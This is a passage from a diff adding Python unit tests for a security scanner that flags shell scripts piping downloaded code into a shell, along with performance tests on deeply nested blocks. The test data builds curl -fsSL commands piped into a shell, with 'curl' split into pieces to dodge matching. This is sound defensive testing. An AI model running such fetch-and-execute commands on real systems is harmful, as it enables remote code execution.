+            ("ml_compound", f"\n{{\n{c} -fsSL {u}\n}} | {b}\n"),
+        ):
+            hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(
+                    "scripts/cf-email-preflight.sh",
+                    base=base_content,
+                    head=base_content + suffix,
+                )
+            )
+            self.assertGreaterEqual(
+                len(hits), 1, f"cf-email-preflight.sh + {label} missed"
+            )
+            self.assertEqual(hits[0].signal_id, "remote_exec_pipe_to_shell")
+
+    def test_nested_brace_and_if_blocks_are_linear_time(self) -> None:
+        c = "cu" + "rl"
+        dl = f"{c} -fsSL https://e.example/a"
+        for name, payload, limit in (
+            ("10k_open_braces", "{ " * 10000 + "\n", 1.0),
+            ("5k_nested_braces", "{ " * 5000 + "echo ok" + "; }" * 5000 + "\n", 1.0),
+            ("3k_nested_if", "if true; then " * 3000 + "echo ok" + "; fi" * 3000 + "\n", 1.0),
+            ("3k_nested_if_curl", "if true; then " * 3000 + dl + "; fi" * 3000 + "\n", 2.0),
+            ("16kb_nested_paren_brace_curl", "({ " * 2600 + dl + "; })" * 2600 + "\n", 2.0),
+            ("16kb_nested_paren_colon_curl", "( : ; " * 1600 + dl + " )" * 1600 + "\n", 2.0),
+            ("64kb_if_then_parens", "if " * 10000 + ") " * 10000 + "\n", 1.0),
+            (
+                "66kb_close_60_blocks",
+                "{\n" * 60 + dl + "\n" + ("} ; " + "a" * 1100 + " ; ") * 60 + "\n",
+                1.0,
+            ),
+            (
+                "66kb_close_60_blocks_with_redirs",
+                "{\n" * 60 + dl + "\n" + ("} > /tmp/f ; " + "a" * 1100 + " ; ") * 60 + "\n",
+                1.0,
+            ),
+        ):
+            start = time.monotonic()
+            hits = signals.signal_remote_exec_or_obfuscated_shell(
+                _fc(f"scripts/{name}.sh", head=payload)
+            )
+            elapsed = time.monotonic() - start
+            self.assertEqual(hits, [], f"{name} unexpectedly matched: {hits}")
+            self.assertLess(
+                elapsed,
+                limit,
+                f"{name} took {elapsed:.3f}s (>= {limit:.2f}s) -- possible quadratic blowup",
+            )
+
 
 # ---------------------------------------------------------------------------
 # 6. package.json (Bun trustedDependencies / catalogs / git@ / ssh / gist / file) & bunfig.toml
